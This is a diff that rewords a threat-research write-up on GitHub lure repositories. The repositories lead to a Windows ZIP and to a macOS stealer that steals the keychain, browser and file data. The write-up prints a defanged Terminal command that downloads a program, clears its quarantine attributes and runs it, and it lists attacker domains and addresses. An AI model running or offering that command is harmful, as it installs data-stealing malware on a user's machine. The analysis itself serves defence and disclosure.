@@ -20,13 +20,13 @@ I found the first of these repositories in November 2026 and opened them in an i
 
 *README of a lure repository\, captured 2026\-11\-29\. The marked button says \"Get instructions\"\, and the picture does not show where it goes*
 
-The second one uses the name of the backup program Acronis, and its topics say "cracked" and "free download". Most of its files had last been changed 27 days before I captured the page, but `index.html` had been changed the day before. GitHub Pages normally shows a file with that name as the front page of a site, so I read the change as an update of the next page in the chain.
+The second one uses the name of the backup program Acronis, and its topics say "cracked" and "free download". On the day of the capture, most of its files had last been changed 27 days earlier, but `index.html` had been changed the day before. GitHub Pages normally shows a file with that name as the front page of a site, so I read the change as an update of the next page in the chain.
 
 ![github file list with index\.html marked and a list of topics such as acronis\-cracked marked](images/5dd736ab0fd5.png)
 
 *A second lure repository\, captured 2026\-11\-29\. \(1\) The web page file\, last changed a day before the capture\. \(2\) Topics that offer a cracked copy*
 
-On this route the link in the README goes to a `github.io` page on the same account. The page below belongs to a repository that offers a gameplay enhancer for a video game. It shows a countdown to a redirect and says that the button can be used if the redirect does not start.
+On this route the link in the README goes to a `github.io` page on the same account. The page below, from a repository that offers a gameplay enhancer for a video game, shows a countdown to a redirect and says that the button can be used if the redirect does not start.
 
 ![dark web page with a download button and the words redirecting in 1 second marked in red](images/4bf92c3e3367.png)
 
@@ -42,7 +42,7 @@ On the second route, two of the repositories link to a `share.google` short link
 
 *The telegra\.ph page behind the short link\, captured 2026\-12\-07\. \(1\) Leads to the ZIP file on GitLab\. \(2\) Leads to the page with the macOS command*
 
-The Windows link gives a ZIP file of about 100 MB hosted on GitLab. I downloaded it in an isolated virtual machine and read its file list without unpacking anything for this case. The list shows one Windows program, two text files and one other large file. A Windows installer from the same route was read later and is described in [fake-desktop-app-share-links](../fake-desktop-app-share-links/).
+The Windows link gives a ZIP file of about 100 MB hosted on GitLab. The copy downloaded in an isolated virtual machine was not unpacked for this case, but its file list shows one Windows program, two text files and one other large file. A Windows installer from the same route was read later and is described in [fake-desktop-app-share-links](../fake-desktop-app-share-links/).
 
 The macOS link opens a second `telegra.ph` page, which tells people to open Terminal and paste this line, shortened here in the middle:
 
@@ -62,13 +62,15 @@ The decoded command downloads a script from `toolset17[.]tools` and runs it, and
 cd $TMPDIR && curl -O hxxps://toolset17[.]tools/qgiaes9ohm1xnpo2 && xattr -c qgiaes9ohm1xnpo2 && chmod +x qgiaes9ohm1xnpo2 && ./qgiaes9ohm1xnpo2
 ```
 
-It saves a program in the temporary folder, clears its extended attributes, makes it executable and starts it. macOS keeps the mark for downloaded files in those attributes. One request that looked like a browser got a different and longer script on the same day, which was not checked a second time. Going by its code, that script stops before it would unpack anything. My guess is that it is there for people who open the address to check it.
+The line saves a program in the temporary folder, clears its extended attributes, where macOS keeps the mark for downloaded files, makes it executable and starts it.
+
+On the same day, one request that looked like a browser got a different and longer script, which was not checked a second time. Going by its code, that script stops before it would unpack anything, and my guess is that it is there for people who open the address to check it.
 
 ## The payload
 
-I retrieved the program and read it without running it. It is a data stealer for macOS, and its decoded configuration holds four servers. Its code uses that list to send data out and to fetch more programs.
+The program that this line fetches, retrieved and read without running it, is a data stealer for macOS. Its decoded configuration holds four servers, and its code uses that list to send data out and to fetch more programs.
 
-The program shows a false System Settings box that asks for the password. It copies the keychain, where macOS keeps passwords, and collects browser data along with Notes and Telegram data. A small AppleScript inside the program collects files from Desktop, Documents and Downloads.
+The program shows a false System Settings box that asks for the password. It copies the keychain, where macOS keeps passwords, and collects browser data along with Notes and Telegram data, while a small AppleScript inside the program collects files from Desktop, Documents and Downloads.
 
 ![code editor with applescript lines that list files on desktop\, in documents and in downloads](images/2c776e6e854a.png)
 
@@ -76,19 +78,19 @@ The program shows a false System Settings box that asks for the password. It cop
 
 The script takes only files that lie directly in those three folders and have one of 11 file types, such as `docx`, `xlsx`, `pdf` and `kdbx`, and it stops at a total of 5 MB. The program then uploads what it collected.
 
-The program can also replace the Ledger wallet app and show a false error message. It downloads a second program and adds a startup entry, `~/Library/LaunchAgents/com.hlpr.agent.plist`, probably to run it. Discord and a list of crypto wallets are named in the program, but the code that would copy that data was not read.
+The program can also replace the Ledger wallet app and show a false error message, and it downloads a second program and adds a startup entry, `~/Library/LaunchAgents/com.hlpr.agent.plist`, probably to run it. Discord and a list of crypto wallets are named in the program too, but the code that would copy that data was not read.
 
 ## Infrastructure
 
 ### Download hosts
 
-The pages of the first route change their download address, and on 2026-11-26 such pages used `activation-suite[.]xyz` and `unlock-tool[.]cc`. By 2026-11-29 one of two such pages pointed at `activation-gateway[.]com` and the other at `activation-gateway[.]cc`. A public scan from 2026-11-27 shows that Cloudflare already had a malware warning on `activation-gateway[.]cc/update/ps-release`.
+The pages of the first route change their download address. On 2026-11-26 such pages used `activation-suite[.]xyz` and `unlock-tool[.]cc`, and by 2026-11-29 one of two such pages pointed at `activation-gateway[.]com` and the other at `activation-gateway[.]cc`. A public scan from 2026-11-27 shows that Cloudflare already had a malware warning on `activation-gateway[.]cc/update/ps-release`.
 
 ![urlscan result page with the scanned address and a suspected malware warning marked](images/6557e010571a.png)
 
 *Public urlscan\.io scan of 2026\-11\-27\. \(1\) The scanned address\, not defanged in the picture\, so don\'t open it\. \(2\) The malware warning from Cloudflare*
 
-All four names were registered between 2026-10-30 and 2026-11-26, and on 2026-12-11 only `activation-gateway[.]com` among them still answered with an address, `150.241.66[.]246`. By 2026-12-22 the other three were on hold, so their names no longer lead anywhere. The registry record of `activation-gateway[.]cc` still showed the hold on 2026-12-24.
+All four names were registered between 2026-10-30 and 2026-11-26. On 2026-12-11 only `activation-gateway[.]com` among them still answered with an address, `150.241.66[.]246`, and by 2026-12-22 the other three were on hold, so their names no longer lead anywhere. The registry record of `activation-gateway[.]cc` still showed the hold on 2026-12-24.
 
 ![registration record with the registration date and the client hold status marked](images/d68c3e602faf.png)
 
@@ -96,7 +98,7 @@ All four names were registered between 2026-10-30 and 2026-11-26, and on 2026-12
 
 ### December
 
-Three more download hosts appeared in December 2026, all registered through NameSilo. The page files of these repositories carry an encoded screen that covers the page and asks you to copy a PowerShell command, and each opens a page on one of the three hosts.
+Three more download hosts appeared in December 2026, all registered through NameSilo. The page files of the December repositories carry an encoded screen that covers the page and asks you to copy a PowerShell command, and each opens a page on one of the three hosts.
 
 | Host | Registered | Repositories by 2026-12-24 |
 |---|---|---|
@@ -108,7 +110,7 @@ Three more download hosts appeared in December 2026, all registered through Name
 
 *The December repositories by the host their page opens\, counted on 2026\-12\-24*
 
-The pages on all three hosts ask you to verify before a command is unlocked. When I loaded them, `verify-unlock[.]cc` and `verify-node[.]cc` answered from the same server address with the same human check. Public scans from two different days show one template on both, with another brand on the check box, and a different template on `bot-protect[.]cc`.
+On all three hosts the page asks you to verify before a command is unlocked. When I loaded them, `verify-unlock[.]cc` and `verify-node[.]cc` answered from the same server address with the same human check. Public scans from two different days show one template on both, with another brand on the check box, and a different template on `bot-protect[.]cc`.
 
 ![three web pages side by side that ask to verify before a command is shown](images/80dce521e8d6.png)
 
@@ -127,7 +129,7 @@ On 2026-12-22 `bot-protect[.]cc` used the name servers `onyx[.]limerence[.]at` a
 
 ### Accounts
 
-The 3,750 December repositories belong to 3,736 accounts, so nearly every account has only one of them. The creation dates of the repositories run from 2023-05-09 to 2026-12-23. For 636 of the accounts the creation date is recorded, all from the repositories added to the list on 2026-12-24. Of those accounts, 471 are from before 2026, while the three hosts were registered in December 2026.
+The 3,750 December repositories belong to 3,736 accounts, so nearly every account has only one of them. The creation dates of the repositories run from 2023-05-09 to 2026-12-23. For 636 of the accounts the creation date is recorded, all from the repositories added to the list on 2026-12-24, and 471 of those accounts are from before 2026, while the three hosts were registered in December 2026.
 
 ![bar chart of account creation years from 2013 to 2026\, highest in 2025 with 177](images/3434eefda3a4.png)
 
@@ -137,23 +139,25 @@ Old accounts would fit accounts taken from other people, but they can also be bo
 
 ### Stealer servers
 
-The four servers in the stealer's configuration are `lewokodwqko[.]icu`, `shopguoerve[.]pro`, `dfsjfisafosdikfos[.]info` and `isosissisisossfiof[.]com`. The first was registered on 2026-07-09 and the last on 2026-08-19. A public scan of the last one from 2026-11-26 shows a login page with the title "MioLab" and the Russian word for login. Whether that is the name of the stealer is not known.
+The four servers in the stealer's configuration are `lewokodwqko[.]icu`, `shopguoerve[.]pro`, `dfsjfisafosdikfos[.]info` and `isosissisisossfiof[.]com`. The first was registered on 2026-07-09 and the last on 2026-08-19. A public scan of the last one from 2026-11-26 shows a login page with the title "MioLab" and the Russian word for login, but whether that is the name of the stealer is not known.
 
 ![screenshot of a dark login page named miolab access with its page title below](images/5afd23ce3e9b.png)
 
 *Public urlscan\.io scan of isosissisisossfiof\[\.\]com\, 2026\-11\-26\. \(1\) The name on the login page\. \(2\) The page title with the Russian word for login*
 
-The hash of that page makes a better pivot than the names. This is the search on urlscan.io, by the hash of the main document:
+The hash of that page makes a better pivot than the names, and this is the search on urlscan.io, by the hash of the main document:
 
 ```
 hash:325a997f6fb1ef2d97af7afbe11f5250240c8aa84bf77c4ccb8a73b832d30e39
 ```
 
-On 2026-12-22 its results included scans of all four stealer servers, and of `kweokdqlwpldpqldpqldq[.]com`, `owqkoqoqoqoqoqqoqoo[.]info`, `wdqoqwdkoqdw[.]info` and `196.251.107[.]171`, with the same main document byte for byte. These three domains and one address are in the indicator list with the role "host with the same page". The match alone does not show that they delivered anything. Programs like this can be rented, so the servers do not show who runs the repositories.
+On 2026-12-22 its results included scans of all four stealer servers, and of `kweokdqlwpldpqldpqldq[.]com`, `owqkoqoqoqoqoqqoqoo[.]info`, `wdqoqwdkoqdw[.]info` and `196.251.107[.]171`, with the same main document byte for byte. These three domains and one address are in the indicator list with the role "host with the same page", and the match alone does not show that they delivered anything. Programs like this can be rented, so the servers do not show who runs the repositories.
 
 ### Reach
 
-No figure was found for how many people downloaded the ZIP file or ran the macOS command. The closest one is the public view counter of the `telegra.ph` page for macOS, which stood at 7,211 views since May 2026 when it was read on 2026-12-07. Most of those views came before November 2026, and `toolset17[.]tools` was registered on 2026-11-01, so they probably predate the command shown above. The counter shows page loads, and one person or a researcher can account for several of them. The view count of the `telegra.ph` page before it is given in [fake-desktop-app-share-links](../fake-desktop-app-share-links/), which shares the `share.google` link.
+No figure was found for how many people downloaded the ZIP file or ran the macOS command. The closest one is the public view counter of the `telegra.ph` page for macOS, which stood at 7,211 views since May 2026 when it was read on 2026-12-07. Most of those views came before November 2026, and `toolset17[.]tools` was registered on 2026-11-01, so they probably predate the command shown above.
+
+The counter shows page loads, and one person or a researcher can account for several of them. The view count of the `telegra.ph` page before it is given in [fake-desktop-app-share-links](../fake-desktop-app-share-links/), which shares the `share.google` link.
 
 On 2026-12-17, 13 of the 14 repositories recorded in November were online, with between 1 and 11 stars each, but a star does not show that anyone followed the link. GitHub shows page views only to people with write access to a repository.
 
@@ -205,9 +209,9 @@ The first four rows come from the repositories, pages and ZIP file list recorded
 
 ## Unknowns
 
-I did not install or run anything for this case, and I did not unpack the ZIP file. The macOS program was read without running it, so none of its behaviour was observed, and the code that would copy Discord or wallet data was not read. None of the four stealer servers was contacted.
+Nothing was installed or run for this case, and the ZIP file was not unpacked. The macOS program was read without running it, so none of its behaviour was observed, and the code that would copy Discord or wallet data was not read. None of the four stealer servers was contacted.
 
-For the December group I read the page files on GitHub. Neither the command that follows the human check nor any malware file was seen, so what these three hosts deliver is not known. The pictures of the lure pages do not show where each page led.
+For the December group I read the page files on GitHub, and neither the command that follows the human check nor any malware file was seen, so what these three hosts deliver is not known. The pictures of the lure pages do not show where each page led.
 
 This case is separate from [windows-defender-cc-lure-repos](../windows-defender-cc-lure-repos/) because the route to the download is different. It does not claim that one operator runs both these repositories and the README-command lures, and it is not attributed to anybody.
 
